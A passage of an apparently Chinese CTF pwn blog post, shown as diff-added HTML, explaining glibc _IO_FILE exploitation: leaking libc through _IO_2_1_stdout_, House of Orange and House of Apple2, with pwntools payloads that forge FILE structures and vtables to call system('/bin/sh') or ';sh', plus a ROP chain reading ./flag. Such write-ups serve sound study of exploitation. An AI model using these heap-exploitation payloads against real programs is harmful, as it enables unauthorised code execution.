0x20  | _IO_write_ptr</span></span><br><span class="line"><span class="comment"># 0x28  | _IO_write_end</span></span><br><span class="line"><span class="comment"># 0x30  | _IO_buf_base</span></span><br><span class="line"><span class="comment"># 0x38  | _IO_buf_end</span></span><br><span class="line"><span class="comment"># 0x40  | _IO_save_base</span></span><br><span class="line"><span class="comment"># 0x48  | _IO_backup_base</span></span><br><span class="line"><span class="comment"># 0x50  | _IO_save_end</span></span><br><span class="line"><span class="comment"># 0x58  | __mbstate_t _IO_state</span></span><br><span class="line"><span class="comment"># 0x60  | __mbstate_t _IO_last_state</span></span><br><span class="line"><span class="comment"># 0x68  | struct _IO_codecvt _codecvt</span></span><br><span class="line"><span class="comment"># 0xd8  | wchar_t _shortbuf[1]</span></span><br><span class="line"><span class="comment"># 0xe0  | const struct _IO_jump_t *_wide_vtable</span></span><br></pre></td></tr></table></figure>
+
+<h5 id="IO-jump-t"><a href="#IO-jump-t" class="headerlink" title="_IO_jump_t"></a>_IO_jump_t</h5><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 扩展结构体 _IO_FILE_plus（包含 vtable）</span></span><br><span class="line"><span class="class"><span class="keyword">struct</span> _<span class="title">IO_FILE_plus</span> &#123;</span></span><br><span class="line">    <span class="class"><span class="keyword">struct</span> _<span class="title">IO_FILE</span> <span class="title">file</span>;</span>             <span class="comment">// 基础 _IO_FILE 结构体</span></span><br><span class="line">    <span class="type">const</span> <span class="class"><span class="keyword">struct</span> _<span class="title">IO_jump_t</span>* <span class="title">vtable</span>;</span>  <span class="comment">// 虚函数表指针（核心利用点）</span></span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
+
+<p>_IO_FILE 实际上是在 _IO_FILE_plus 当中的，地址紧随其后的是<code>_IO_jump_t*</code></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/002.png"></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># ============ 表 3：struct _IO_jump_t（总长 0xa8，21 槽，位于 chunk_addr+0x200）============</span></span><br><span class="line"><span class="comment"># 偏移  | 槽</span></span><br><span class="line"><span class="comment"># ------+------------------</span></span><br><span class="line"><span class="comment"># 0x00  | __dummy</span></span><br><span class="line"><span class="comment"># 0x08  | __dummy2</span></span><br><span class="line"><span class="comment"># 0x10  | __finish</span></span><br><span class="line"><span class="comment"># 0x18  | __overflow</span></span><br><span class="line"><span class="comment"># 0x20  | __underflow</span></span><br><span class="line"><span class="comment"># 0x28  | __uflow</span></span><br><span class="line"><span class="comment"># 0x30  | __pbackfail</span></span><br><span class="line"><span class="comment"># 0x38  | __xsputn</span></span><br><span class="line"><span class="comment"># 0x40  | __xsgetn</span></span><br><span class="line"><span class="comment"># 0x48  | __seekoff</span></span><br><span class="line"><span class="comment"># 0x50  | __seekpos</span></span><br><span class="line"><span class="comment"># 0x58  | __setbuf</span></span><br><span class="line"><span class="comment"># 0x60  | __sync</span></span><br><span class="line"><span class="comment"># 0x68  | __doallocate</span></span><br><span class="line"><span class="comment"># 0x70  | __read</span></span><br><span class="line"><span class="comment"># 0x78  | __write</span></span><br><span class="line"><span class="comment"># 0x80  | __seek</span></span><br><span class="line"><span class="comment"># 0x88  | __close</span></span><br><span class="line"><span class="comment"># 0x90  | __stat</span></span><br><span class="line"><span class="comment"># 0x98  | __showmanyc</span></span><br><span class="line"><span class="comment"># 0xa0  | __imbue</span></span><br></pre></td></tr></table></figure>
+
+<p>而 vtable 本质是指向 <code>_IO_jump_t </code>结构体的指针，而 _IO_jump_t 里的每一个成员都是函数指针，glibc 内部的标准 IO 函数（如 fflush、fwrite、fclose 等）最终都会通过这些函数指针执行具体逻辑。</p>
+<h4 id="FSOP："><a href="#FSOP：" class="headerlink" title="FSOP："></a>FSOP：</h4><p>FSOP 的核心思想就是劫持_IO_list_all 的值来伪造链表和其中的_IO_FILE 项，但是单纯的伪造只是构造了数据还需要某种方法进行触发。FSOP 选择的触发方法是调用_IO_flush_all_lockp，这个函数会刷新_IO_list_all 链表中所有项的文件流，相当于对每个 FILE 调用 fflush，也对应着会调用_IO_FILE_plus.vtable 中的_IO_overflow</p>
+<p>具体内容去看基础知识的 __IO_FILE之FSOP链：</p>
+<p><code>&lt;!-- 这是一个链接，标题为：https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/IO_FILE%E4%B9%8BFSOP%E9%93%BE/ --&gt; [https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/IO_FILE%E4%B9%8BFSOP%E9%93%BE/](https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/IO_FILE%E4%B9%8BFSOP%E9%93%BE/)</code></p>
+<h3 id="IO-2-1-stdout-泄露-libc-base："><a href="#IO-2-1-stdout-泄露-libc-base：" class="headerlink" title="IO_2_1_stdout 泄露 libc_base："></a><em>IO_2_1_stdout</em> 泄露 libc_base：</h3><h4 id="利用背景-例-2021长城杯-K1ng-in-h3Ap-I："><a href="#利用背景-例-2021长城杯-K1ng-in-h3Ap-I：" class="headerlink" title="利用背景-例[2021长城杯]K1ng_in_h3Ap_I："></a>利用背景-例[2021长城杯]K1ng_in_h3Ap_I：</h4><p><em>IO_2_1_stdout</em> 泄露 libc_base 的利用背景是在一些难以泄露 libc 的条件下，例如缺少 show 函数。</p>
+<p>常见于 2.31 往下的低版本。</p>
+<p>在 pwndbg 当中，利用 <code>p _IO_2_1_stdout_</code>即可查看<code>_IO_2_1_stdout_</code>的结构体：</p>
+<h5 id="IO-2-1-stdout"><a href="#IO-2-1-stdout" class="headerlink" title="IO_2_1_stdout"></a><em>IO_2_1_stdout</em></h5><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br></pre></td><td class="code"><pre><span class="line">$<span class="number">6</span> = &#123;</span><br><span class="line">  file = &#123;</span><br><span class="line">    _flags         = <span class="number">0xfbad2887</span>,                                        <span class="comment">// +0x00</span></span><br><span class="line">    _IO_read_ptr   = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x08</span></span><br><span class="line">    _IO_read_end   = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x10</span></span><br><span class="line">    _IO_read_base  = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x18</span></span><br><span class="line">    _IO_write_base = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x20</span></span><br><span class="line">    _IO_write_ptr  = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x28</span></span><br><span class="line">    _IO_write_end  = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x30</span></span><br><span class="line">    _IO_buf_base   = <span class="number">0x7109e89c56a3</span> &lt;_IO_2_1_stdout_+<span class="number">131</span>&gt; <span class="string">&quot;\n&quot;</span>,         <span class="comment">// +0x38</span></span><br><span class="line">    _IO_buf_end    = <span class="number">0x7109e89c56a4</span> &lt;_IO_2_1_stdout_+<span class="number">132</span>&gt; <span class="string">&quot;&quot;</span>,           <span class="comment">// +0x40</span></span><br><span class="line">    _IO_save_base  = <span class="number">0x0</span>,                                               <span class="comment">// +0x48</span></span><br><span class="line">    _IO_backup_base= <span class="number">0x0</span>,                                               <span class="comment">// +0x50</span></span><br><span class="line">    _IO_save_end   = <span class="number">0x0</span>,                                               <span class="comment">// +0x58</span></span><br><span class="line">    _markers       = <span class="number">0x0</span>,                                               <span class="comment">// +0x60</span></span><br><span class="line">    _chain         = <span class="number">0x7109e89c48e0</span> &lt;_IO_2_1_stdin_&gt;,                   <span class="comment">// +0x68</span></span><br><span class="line">    _fileno        = <span class="number">0x1</span>,                                               <span class="comment">// +0x70</span></span><br><span class="line">    _flags2        = <span class="number">0x0</span>,                                               <span class="comment">// +0x74</span></span><br><span class="line">    _old_offset    = <span class="number">0xffffffffffffffff</span>,                                <span class="comment">// +0x78</span></span><br><span class="line">    _cur_column    = <span class="number">0x0</span>,                                               <span class="comment">// +0x80</span></span><br><span class="line">    _vtable_offset = <span class="number">0x0</span>,                                               <span class="comment">// +0x82</span></span><br><span class="line">    _shortbuf      = <span class="string">&quot;\n&quot;</span>,                                              <span class="comment">// +0x83</span></span><br><span class="line">    _lock          = <span class="number">0x7109e89c6780</span> &lt;_IO_stdfile_1_lock&gt;,               <span class="comment">// +0x88</span></span><br><span class="line">    _offset        = <span class="number">0xffffffffffffffff</span>,                                <span class="comment">// +0x90</span></span><br><span class="line">    _codecvt       = <span class="number">0x0</span>,                                               <span class="comment">// +0x98</span></span><br><span class="line">    _wide_data     = <span class="number">0x7109e89c47a0</span> &lt;_IO_wide_data_1&gt;,                  <span class="comment">// +0xa0</span></span><br><span class="line">    _freeres_list  = <span class="number">0x0</span>,                                               <span class="comment">// +0xa8</span></span><br><span class="line">    _freeres_buf   = <span class="number">0x0</span>,                                               <span class="comment">// +0xb0</span></span><br><span class="line">    __pad5         = <span class="number">0x0</span>,                                               <span class="comment">// +0xb8</span></span><br><span class="line">    _mode          = <span class="number">0xffffffff</span>,                                        <span class="comment">// +0xc0</span></span><br><span class="line">    _unused2       = <span class="string">&#x27;\000&#x27;</span> &lt;repeats <span class="number">19</span> times&gt;                          <span class="comment">// +0xc4 (20 字节)</span></span><br><span class="line">  &#125;,</span><br><span class="line">  vtable           = <span class="number">0x7109e89c36e0</span> &lt;__GI__IO_file_jumps&gt;               <span class="comment">// +0xd8 (结构体末尾)</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/003.png"></p>
+<p><code>_IO_2_1_stdout_</code>有一个特性，就是距离 libc_base 的偏移是固定不变的，也就意味着泄露出<code>_IO_2_1_stdout_</code>同样可以拿到 <code>libc_base</code>,同样的，他和其他的一些函数表偏移也是固定的。在<code>[2021长城杯]K1ng_in_h3Ap_I</code>这道题目中就是利用 printf 表和<code>_IO_2_1_stdout_</code>之间的偏移，先泄露 printf 的低 16 位然后去拿<code>_IO_2_1_stdout_</code>的低 4 位。由于缺少 show 函数，因此构造了一个 unsortedbin，利用其 fd&#x2F;bk 指向 main_arena 附近的特性篡改其低 4 位，然后重新申请出来，拿到一个在<code>_IO_2_1_stdout_</code>附近的堆地址。</p>
+<p>其调用链是这样的：可以利用<code>_IO_SYSWRITE</code>打印</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">_IO_puts </span><br><span class="line">    --&gt;&gt;_IO_new_file_xsputn </span><br><span class="line">    --&gt;&gt; _IO_OVERFLOW</span><br><span class="line">    --&gt;&gt; _IO_do_write(_IO_new_do_write) </span><br><span class="line">    --&gt;&gt; _new_do_write</span><br><span class="line">    --&gt;&gt; _IO_SYSWRITE     </span><br></pre></td></tr></table></figure>
+
+<p>需要篡改 stdout 的一些值，一般可以这样伪造结构：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">struct_file = flat(&#123;</span><br><span class="line">    <span class="number">0x0</span>: p64(<span class="number">0xfbad1800</span>),                  <span class="comment"># _flags     魔数绕过</span></span><br><span class="line">    <span class="number">0x08</span>: p64(<span class="number">0</span>),                          <span class="comment"># _IO_read_ptr</span></span><br><span class="line">    <span class="number">0x10</span>: p64(<span class="number">0</span>),                          <span class="comment"># _IO_read_end</span></span><br><span class="line">    <span class="number">0x18</span>: p64(<span class="number">0</span>),                          <span class="comment"># _IO_read_base</span></span><br><span class="line">    <span class="number">0x20</span>: p8(<span class="number">0</span>)/<span class="keyword">or</span> p64(fake_addr),         <span class="comment"># _IO_write_base  填入想要打印的起始地址</span></span><br><span class="line">&#125;, filler=<span class="string">b&#x27;\x00&#x27;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>最终打印的内容由 <code>_IO_write_base</code>和<code>_IO_write_ptr</code>决定，glibc 会默认 stdout 内存在一段缓冲区</p>
+<p>在修改完这些内容的时候，只要是触发了标准输出，就会调用<code>_IO_SYSWRITE</code>打印，会从 IO_write_base 指向的地址开始，一直打印到 _IO_write_ptr 指向的地址之前。</p>
+<p><strong>需要绕过的条件一般有这些：</strong></p>
+<ol>
+<li>_flags 保留 <code>_IO_MAGIC</code>，避免 FILE 非法</li>
+<li>_flags 清掉 <code>_IO_NO_WRITES</code>，保证 stdout 可写</li>
+<li>_flags 设置 <code>_IO_CURRENTLY_PUTTING</code>，让它走输出路径</li>
+<li>read 指针清零，避免读写状态干扰</li>
+<li>_IO_write_base 低字节清零，使 <code>_IO_write_ptr &gt; _IO_write_base</code></li>
+</ol>
+<p>一般来说我们篡改的都是<code>_flags</code>和<code>_IO_write_base</code>，<code>_flags</code>篡改为魔数 0xfbad1800 就可以绕过前面的条件；把<code>_IO_write_base</code>最低位清 0，根据我们在 pwndbg 调试出的结构体及其地址可知，<code>_IO_write_base</code>的值实际上距离 <code>_IO_2_1_stdout_</code> 并不远，我们只要做到低位清零就可以在缓冲区内打印出 <code>_IO_2_1_stdout_</code> 的实际地址，然后去泄露 libc。</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/004.png"></p>
+<h3 id="House-Of-Orange"><a href="#House-Of-Orange" class="headerlink" title="House_Of_Orange"></a>House_Of_Orange</h3><h4 id="利用要求："><a href="#利用要求：" class="headerlink" title="利用要求："></a>利用要求：</h4><p>仅限于 glibc-2.23 版本，2.24+ 开始这类直接伪造 vtable 的打法明显受限。主要是缺少 show 的情况下使用</p>
+<p>house_of_orange 的手法主要分三步：</p>
+<ol>
+<li>第一步是在没有 show 的情况下拿到一个 unsortedbin，其原理就是通过堆溢出修改 <code>top_chunk</code> 的 size 为 <code>0xfa1</code>(合适即可)，然后申请 0x1000 大小的堆块，当 gllibc 发现 <code>top_chunk</code>不能满足 0x1000 大小的内存申请，就会触发 sysmalloc，系统会调用 mmap 扩展堆空间，并将剩余的 <code>top_chunk</code>自动释放进入 Unsortedbin，这个手法在 <code>[CISCN2024 初赛]orange_cat_diary</code> 有体现。</li>
+<li>第二步是利用 Unsortedbin_attack 篡改 bk，把 _IO_list_all 指向 Unsortedbin 堆头，然后伪造数据：</li>
+</ol>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">fake_file = flat(</span><br><span class="line">    p64(<span class="number">0</span>) * <span class="number">3</span> + p64(system_addr),  </span><br><span class="line">    <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">0x400</span>,</span><br><span class="line">    <span class="string">b&#x27;/bin/sh\x00&#x27;</span>,                 <span class="comment"># prev_size   _flags</span></span><br><span class="line">    <span class="number">0x61</span>,                           <span class="comment"># size        _IO_read_ptr</span></span><br><span class="line">    <span class="number">0</span>,                              <span class="comment"># fd          _IO_read_end</span></span><br><span class="line">    io_list_all - <span class="number">0x10</span>,             <span class="comment"># bk          _IO_read_base</span></span><br><span class="line">    <span class="number">0</span>,                              <span class="comment">#             _IO_write_base</span></span><br><span class="line">    <span class="number">1</span>,                              <span class="comment">#             _IO_write_ptr</span></span><br><span class="line">    <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">0xa8</span>,</span><br><span class="line">    heap_addr + <span class="number">0x10</span>,               <span class="comment">#             vtable</span></span><br><span class="line">)</span><br></pre></td></tr></table></figure>
+
+<ol start="3">
+<li>最后就是利用 malloc 触发异常</li>
+</ol>
+<p>最后的 IO_FILE链通常为 <code>malloc报错</code> -&gt; <code>malloc_printerr</code> -&gt; <code>__libc_message</code> -&gt; <code>abort</code> -&gt;<code>fflush</code> -&gt; <code>IO_fflush</code> -&gt; _<code>IO_flush_all</code> -&gt; <code>_IO_flush_all_lockp</code> -&gt; <code>_IO_OVERFLOW</code>-&gt;<code>vtable</code></p>
+<h5 id="以houseoforange-hitcon-2016-为例，说一下-house-of-orange-触发流程‘"><a href="#以houseoforange-hitcon-2016-为例，说一下-house-of-orange-触发流程‘" class="headerlink" title="以houseoforange_hitcon_2016 为例，说一下 house_of_orange 触发流程‘"></a>以houseoforange_hitcon_2016 为例，说一下 house_of_orange 触发流程‘</h5><ol>
+<li>利用篡改 Unsortedbin 的 size 来触发 malloc 异常，这里篡改为了<code>0x61</code></li>
+<li>当 malloc 检测到堆结构异常，进入：<code>malloc_printerr</code> -&gt; <code>__libc_message</code> -&gt; <code>abort</code></li>
+<li><code>abort</code> 过程中会调用 <code>_IO_flush_all_lockp(0)</code> 刷新所有流，开始遍历 <code>_IO_list_all</code></li>
+<li>由于 <code>UnSortedbin_attack</code> 导致<code>_IO_list_all</code> 的起始位置正好是 Unsortedbin 的堆头</li>
+<li>检查 <code>_IO_list_all</code>数据：<code>_mode &lt;= 0</code>，并且 <code>_IO_write_ptr &gt; _IO_write_base</code></li>
+<li>这里我们把 <code>_mode</code> 清零，将<code>_IO_write_ptr</code>设置成 1，<code>_IO_write_base</code>设置成 0条件</li>
+<li>满足以上后进入 <code>_IO_OVERFLOW(fp, EOF)</code></li>
+<li>由于 glibc 2.23 没有新版本的 vtable 合法性检查，所以可以直接把 <code>fp-&gt;vtable</code> 指向堆上的 fake vtable</li>
+<li><code>fake_vtable +0x18</code> 位置放的是 system</li>
+<li>所以最终调用的是：<code>system(fp)</code>，<code>fake _IO_FILE</code> 的开头就是 <code>/bin/sh\x00</code>即为 fp</li>
+<li>等价于执行：<code>system(&quot;/bin/sh&quot;)</code></li>
+</ol>
+<h3 id="House-Of-Apple2"><a href="#House-Of-Apple2" class="headerlink" title="House_Of_Apple2"></a>House_Of_Apple2</h3><h4 id="利用条件："><a href="#利用条件：" class="headerlink" title="利用条件："></a>利用条件：</h4><ol>
+<li>能够刷新IO流，能控制程序执行 IO 操作，包括但不限于：从 main 函数返回、调用 exit 函数、通过__malloc_assert 触发</li>
+<li>能够泄露libc基址和heap地址</li>
+<li>能控制_IO_FILE 的 vtable 和_wide_data，一般使用 largebin attack 去控制</li>
+</ol>
+<h4 id="利用思路："><a href="#利用思路：" class="headerlink" title="利用思路："></a>利用思路：</h4><p>当程序异常终止或调用 <code>exit()</code> 时，glibc 会遍历全局链表 <code>_IO_list_all</code> 并刷新所有流（调用 <code>_IO_flush_all_lockp</code>）。如果我们将 <code>_IO_list_all</code> 指向我们伪造的 <code>_IO_FILE</code> 结构，并将该结构体的 vtable 设为合法的 <code>_IO_wfile_jumps</code>，就会顺次发生以下调用：</p>
+<ol>
+<li>调用 <code>_IO_OVERFLOW</code>，即 <code>_IO_wfile_overflow</code>。</li>
+<li>在 <code>_IO_wfile_overflow</code> 中，如果满足一定条件，会调用 <code>_IO_wdoallocbuf</code>。</li>
+<li><code>_IO_wdoallocbuf</code> 会调用宽字符虚表（<code>_wide_vtable</code>）中的 <code>doallocate</code> 函数：<code>fp</code>-&gt;<code>_wide_data</code>-&gt;<code>_wide_vtable</code>-&gt;<code>doallocate(fp)</code></li>
+</ol>
+<p>在 House of Apple 2 中，攻击者可以利用 largebin attack 向 IO_list_all 里面写入一个可控的堆地址，在这个堆块中伪造 _wide_data 和 _wide_vtable，将 doallocate 替换为 system 的地址。由于调用时传入的参数 fp 就是我们伪造的结构体本身的地址，只要在结构体开头写入 &#x2F;bin&#x2F;sh 或 ;sh，就能完美执行 system(“;sh”)。</p>
+<h5 id="例-1：-LitCTF2024-heap-2-35"><a href="#例-1：-LitCTF2024-heap-2-35" class="headerlink" title="例 1：[LitCTF2024]heap-2.35"></a>例 1：[LitCTF2024]heap-2.35</h5><p>简单说一下题目，存在 UAF，且 edit 没有大小限制，可以越界写，该题目也并没有开启沙箱。</p>
+<p>前面的思路大致就是利用一个 largebin 泄露 libc_base 和 heap_base。之后利用 largebin_attack_unlink 去往堆内存中写 <code>_IO_list_all</code>，然后伪造 <code>_IO_list_all</code> 表去拿 binsh</p>
+<p>详情可以看：<code>&lt;!-- 这是一个链接，标题为：https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/HouseofApple2libc-2.35/LitCTF2024heap-2.35/ --&gt; [https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/HouseofApple2libc-2.35/LitCTF2024heap-2.35/](https://idcm-svg.github.io/HFTTC.github.io/2026/05/23/HouseofApple2libc-2.35/LitCTF2024heap-2.35/)</code>这里面有完整的 wp 解释。</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">edit(<span class="number">8</span>, <span class="string">b&#x27;A&#x27;</span> * <span class="number">0x10</span> + p32(<span class="number">0xfffff7f5</span>) + <span class="string">b&#x27;;sh\x00&#x27;</span>)   <span class="comment"># 实际是写到了chunk头</span></span><br><span class="line"></span><br><span class="line">fake_io_file = flat(                                  <span class="comment"># chunk_user区域</span></span><br><span class="line">    &#123;</span><br><span class="line">        <span class="number">0x000</span>: p64(<span class="number">0</span>) * <span class="number">2</span>,                      <span class="comment"># _IO_read_end / _IO_read_base = 0</span></span><br><span class="line">        <span class="number">0x010</span>: p64(<span class="number">1</span>) + p64(<span class="number">2</span>),                 <span class="comment"># _IO_write_base = 1, _IO_write_ptr = 2  -&gt; _mode≤0 分支要求 write_ptr &gt; write_base</span></span><br><span class="line">        <span class="number">0x090</span>: p64(chunk_addr + <span class="number">0x100</span>),         <span class="comment"># _wide_data  (@ _IO_FILE+0xa0) -&gt; 伪造 _IO_wide_data</span></span><br><span class="line">        <span class="number">0x0b0</span>: p64(<span class="number">0xffffffffffffffff</span>),         <span class="comment"># _mode       (@ _IO_FILE+0xc0) = -1 -&gt; 宽字符分支</span></span><br><span class="line">        <span class="number">0x0c8</span>: p64(io_wfile_jumps),             <span class="comment"># vtable      (@ _IO_FILE+0xd8) = 合法表过 vtable 校验</span></span><br><span class="line">        <span class="number">0x1d0</span>: p64(chunk_addr + <span class="number">0x200</span>),         <span class="comment"># _wide_vtable (@ 0x100 + 0xe0) -&gt; 伪造虚表</span></span><br><span class="line">        <span class="number">0x258</span>: p64(system),                     <span class="comment"># 伪造虚表 doallocate 槽 (@ 0x200 + 0x68) = system</span></span><br><span class="line">    &#125;,</span><br><span class="line">    filler=<span class="string">b&quot;\x00&quot;</span>,</span><br><span class="line">)</span><br><span class="line"></span><br><span class="line">edit(<span class="number">0</span>, fake_io_file)</span><br><span class="line">exit()                                          <span class="comment"># 触发abort()</span></span><br></pre></td></tr></table></figure>
+
+<p>_IO_FILE 刷新流思路：</p>
+<ol>
+<li>exit(0) 进程退出，之后刷新所有流，遍历全局 <code>_IO_list_all</code> 链表</li>
+<li>校验 _flags，可以填入魔数<code>0xfffff7f5</code>绕过 flockfile</li>
+<li><code>_lock</code>置 0 ，进入条件判断，进行校验 <code>_mode</code></li>
+<li><code>_mode</code>填入 <code>0xffffffffffffffff = -1</code>，当 <code>_mode&lt;=0</code>，比较 <code>write_ptr</code> 和 <code>write_base</code></li>
+<li>若<code>_IO_write_ptr</code> &gt; <code>_IO_write_base</code>，进入<code>_IO_OVERFLOW</code> 宏</li>
+<li><code>_IO_OVERFLOW</code> 宏会校验 <code>vtable</code>，我们填写合法的 <code>_IO_wfile_jumps</code> 即可</li>
+<li>合法的<code>_IO_wfile_jumps</code>会调用 <code>vtable-&gt;_overflow</code>&#x3D;<code>_IO_wfile_overflow(fp,EOF)</code></li>
+<li>之后会进行<code>_IO_wfile_overflow(fp,EOF)</code>的对 _flags 三层校验，前面以及填入过魔数进行绕过了。</li>
+<li>之后会调用 <code>_IO_wdoallocbuf</code>，我们篡改<code>_IO_jump_t</code>的<code>_doallocate</code>为 <code>system</code></li>
+<li>然后会执行<code>(*_wide_vtable-&gt;doallocate)(fp)</code> &#x3D; <code>system(chunk_addr)</code></li>
+<li>chunk_addr 以及被修改为<code>\xf5\xf7\xff\xff;sh\x00</code>就会执行<code>system(\xf5\xf7\xff\xff;sh\x00)</code></li>
+<li>最终我们可以获取到 shell：</li>
+</ol>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/005.png"></p>
+<h5 id="例-2：qwbs8-baby-heap"><a href="#例-2：qwbs8-baby-heap" class="headerlink" title="例 2：qwbs8_baby_heap"></a>例 2：qwbs8_baby_heap</h5><p>简单说一下这一题题目信息：UAF，正常 edit，只能 show 一次，第二次触发 exit，开启沙箱，堆不可执行。</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><span class="line">start_addr = heap_addr</span><br><span class="line">widedata_addr = start_addr + <span class="number">0xe0</span></span><br><span class="line"></span><br><span class="line">struct_file = flat(&#123;</span><br><span class="line">    <span class="number">0x0</span>: p64(<span class="number">0</span>),</span><br><span class="line">    <span class="number">0x18</span>: p64(leave_ret),</span><br><span class="line">    <span class="number">0x28</span>: p64(libc.sym[<span class="string">&#x27;_IO_list_all&#x27;</span>] - <span class="number">0x20</span>),         <span class="comment"># _IO_write_ptr,0x20 = _IO_write_base = 0</span></span><br><span class="line">    <span class="number">0x48</span>: p64(orw_addr),</span><br><span class="line">    <span class="number">0xa0</span>: p64(widedata_addr),</span><br><span class="line">    <span class="number">0xd8</span>: p64(wfile),                                   <span class="comment"># vtable _IO_wfile_jumps_maybe_mmap</span></span><br><span class="line">&#125;, filler=<span class="string">b&#x27;\x00&#x27;</span>)</span><br><span class="line"></span><br><span class="line">struct_widedata = flat(&#123;</span><br><span class="line">    <span class="number">0xe0</span>: p64(widedata_addr + <span class="number">0xe8</span>),                    <span class="comment"># _wide_data</span></span><br><span class="line">    <span class="number">0x150</span>: p64(magic),                                  <span class="comment"># _IO_jump_t-&gt; _IO_wdoallocate</span></span><br><span class="line">&#125;, filler=<span class="string">b&#x27;\x00&#x27;</span>)</span><br><span class="line"></span><br><span class="line">orw = <span class="string">b&#x27;./flag\x00\x00&#x27;</span>  </span><br><span class="line">orw += p64(pop_rdx_r12) + p64(<span class="number">0</span>) + p64(start_addr - <span class="number">0x10</span>)  </span><br><span class="line">orw += p64(pop_rdi) + p64(heap_base)  </span><br><span class="line">orw += p64(pop_rsi) + p64(<span class="number">0x10000</span>)  </span><br><span class="line">orw += p64(pop_rdx_r12) + p64(<span class="number">7</span>) + p64(<span class="number">7</span>)  </span><br><span class="line">orw += p64(libc.sym[<span 